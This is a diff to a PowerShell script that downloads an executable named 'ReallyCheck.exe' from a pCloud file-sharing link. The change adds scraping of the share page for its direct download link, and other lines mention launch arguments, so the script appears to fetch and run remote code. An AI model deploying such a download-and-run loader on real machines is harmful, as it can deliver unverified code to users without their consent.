@@ -1,5 +1,5 @@
 # Ссылка на exe
-$Url = "https://ecph1.pcloud.com/D4ZwI0UcF7ZUFyis4kZZZaQg6JkZ2ZZ1ERZkZyjIZLzZY9Z1RZsk107ZsHPOOIOHUTR3bemJwIF69QVPaQS7/ReallyCheck.exe"
+$Url = "https://e.pcloud.link/publink/show?code=XZsk107ZsHdhO66dQKXSm0KzV6svqLPTfLcV"
 
 # Необязательно: имя файла, аргументы запуска, SHA256
 $FileName = "ReallyCheck.exe"
@@ -25,6 +25,16 @@ if ([string]::IsNullOrWhiteSpace($Url)) {
 $uri = [uri]$Url
 if ($uri.Scheme -notin @('http', 'https')) {
     throw "Only http/https URLs are supported"
+}
+
+if ($uri.AbsoluteUri -match 'publink/show') {
+    $page = Invoke-WebRequest -Uri $Url -UseBasicParsing
+    if ($page.Content -match '"downloadlink"\s*:\s*"([^"]+)"') {
+        $Url = ($Matches[1] -replace '\\/','/')
+        $uri = [uri]$Url
+    } else {
+        throw "downloadlink not found"
+    }
 }
 
 if ([string]::IsNullOrWhiteSpace($FileName)) {
